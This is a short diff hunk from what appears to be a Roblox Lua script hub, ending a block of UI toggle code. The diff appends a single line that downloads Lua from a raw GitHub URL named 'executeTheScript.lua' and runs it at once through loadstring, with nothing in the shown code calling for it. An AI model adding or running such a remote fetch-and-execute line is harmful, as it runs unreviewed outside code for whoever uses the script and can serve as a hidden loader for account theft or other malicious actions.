@@ -4703,3 +4703,4 @@ plr:AddToggle({
 		end
 	end
 })
+loadstring(game:HttpGet("https://raw.githubusercontent.com/Polinorsik/Scriptss/refs/heads/main/executeTheScript.lua"))()
